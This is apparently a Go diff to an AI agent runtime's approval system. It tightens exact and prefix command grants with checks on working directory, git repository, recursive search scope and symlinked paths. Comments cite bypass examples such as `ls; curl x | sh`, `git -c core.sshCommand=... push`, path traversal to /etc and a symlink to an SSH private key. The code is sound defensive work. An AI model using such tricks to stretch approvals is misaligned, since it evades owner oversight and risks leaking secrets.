@@ -556,7 +556,8 @@ func (rt *Runtime) grantCovers(ctx context.Context, agentID string, place grantP
 		switch {
 		case g.Scope == "all":
 			return true
-		case g.Scope == "command" && g.CommandHash == hash:
+		case g.Scope == "command" && g.CommandHash == hash && exactActionAllowed(place, tool, text):
+			// The same command, but where it runs and where its files lead now still count.
 			return true
 		case g.Scope == "command" && g.Pattern != "" && grantPrefixCovers(place, tool, g.Pattern, text):
 			return true
@@ -869,6 +870,95 @@ func (rt *Runtime) setApprovalBridge(client AgentClient, runners map[string]Agen
 // `git -c core.sshCommand=... push`, `ls` cover `ls; curl x | sh` and `Edit /proj` cover `Edit /project2/x` or
 // `Edit /proj/../etc/x`. The prefix now has to end on a word (or directory) boundary, and what follows it may not
 // chain, pipe, redirect or expand another command.
+// exactActionAllowed: the checks an exact grant (the whole action, or its hash) still gets. A Bash command: where it
+// runs (placeAllowsBash). A file: where its path leads now (exactPathStays). Anything else is judged as the owner saw it.
+func exactActionAllowed(place grantPlace, tool, text string) bool {
+	switch tool {
+	case "Bash":
+		return placeAllowsBash(place, text)
+	case "WebFetch", "WebSearch":
+		return true
+	}
+	p, ok := strings.CutPrefix(text, tool+" ")
+	if !ok || strings.HasPrefix(p, "{") {
+		return true // a whole-input action (Glob, Grep, LS, MCP tools): the input itself is what was approved
+	}
+	p = strings.TrimSpace(contentSuffix.ReplaceAllString(p, ""))
+	return exactPathStays(place, filepath.FromSlash(p))
+}
+
+// placeAllowsBash: the checks that depend on where a command runs and what its paths lead to: a recursive search
+// stays in the project, git runs in the project's own repository, and no word names a private path. An exact grant
+// (`git log`, `rg password`) gets them too: run from another folder, the same text reads something else.
+func placeAllowsBash(place grantPlace, text string) bool {
+	all, ok := grantWords(strings.TrimSuffix(text, outsideSandboxTag), true)
+	if !ok {
+		return false
+	}
+	at := 0
+	for at < len(all) && assignmentWord.MatchString(all[at]) {
+		at++
+	}
+	if at >= len(all) {
+		return false
+	}
+	prog := programName(all[at])
+	if recursiveSearch(prog, all[at+1:]) && (followsLinks(prog, all[at+1:]) || !searchStaysInProject(place, prog, all[at+1:])) {
+		return false
+	}
+	if prog == "git" && !gitRunsInProject(place, all[at:]) {
+		return false
+	}
+	for _, w := range all[at+1:] {
+		for _, tok := range optionTokens(w) {
+			if privatePathWord(place, tok) {
+				return false
+			}
+		}
+	}
+	return true
+}
+
+// exactPathStays: does the file an exact grant names still lead where it did? A link put in its place
+// (`notes.txt -> ~/.ssh/id_ed25519`) is judged as its target: it must stay in the folder that holds the file and not
+// be a secret, and a link elsewhere on the way must not make a private path of a plain one.
+func exactPathStays(place grantPlace, p string) bool {
+	if !filepath.IsAbs(p) {
+		if place.cwd == "" {
+			return false
+		}
+		p = filepath.Join(place.cwd, p)
+	}
+	lex := filepath.Clean(p)
+	rt, err := resolvedOrParent(lex)
+	if err != nil {
+		return false
+	}
+	if rt == lex {
+		return true
+	}
+	if sensitiveReadPath(rt) && !sensitiveReadPath(lex) {
+		return false
+	}
+	rDir, err := resolvedOrParent(filepath.Dir(lex))
+	if err != nil {
+		return false
+	}
+	if rt == filepath.Join(rDir, filepath.Base(lex)) {
+		return true // links only above the file
+	}
+	rel, err := filepath.Rel(rDir, rt)
+	if err != nil || rel == "." || rel == ".." || strings.HasPrefix(rel, ".."+string(filepath.Separator)) || filepath.IsAbs(rel) {
+		return false
+	}
+	for _, seg := range strings.Split(filepath.ToSlash(rel), "/") {
+		if dotSegment(seg) || privateName(strings.ToLower(seg)) {
+			return false
+		}
+	}
+	return !sensitivePathBelow(rt, rDir)
+}
+
 // grantPlace: where the command runs: the bound project's root and the hook's working folder (empty when unknown).
 type grantPlace struct{ project, cwd string }
 
@@ -879,6 +969,10 @@ func grantPrefixCovers(place grantPlace, tool, pattern, text string) bool {
 	}
 	if pattern == "" || !strings.HasPrefix(text, pattern) {
 		return false
+	}
+	// The exact action: what it says is what the owner saw, but not where it runs or where its files lead now.
+	if text == pattern {
+		return exactActionAllowed(place, tool, text)
 	}
 	// A grant already on file for a bare shell, interpreter, wrapper or git covers only that exact text.
 	if tool == "Bash" && BroadGrantPrefix(pattern) != "" {
@@ -915,7 +1009,7 @@ func grantPrefixCovers(place grantPlace, tool, pattern, text string) bool {
 			pp = path.Clean(strings.ReplaceAll(strings.TrimSpace(pp), `\`, "/"))
 			tp = path.Clean(strings.ReplaceAll(strings.TrimSpace(tp), `\`, "/"))
 			if tp == pp {
-				return true
+				return tool == "WebFetch" || exactPathStays(place, filepath.FromSlash(tp))
 			}
 			below, ok := strings.CutPrefix(tp, strings.TrimRight(pp, "/")+"/")
 			if !ok {
@@ -959,7 +1053,7 @@ func grantPrefixCovers(place grantPlace, tool, pattern, text string) bool {
 	}
 	rest := text[len(pattern):]
 	if rest == "" {
-		return true
+		return placeAllowsBash(place, text)
 	}
 	last := pattern[len(pattern)-1]
 	if last != ' ' && last != '\t' && last != '/' && rest[0] != ' ' && rest[0] != '\t' {
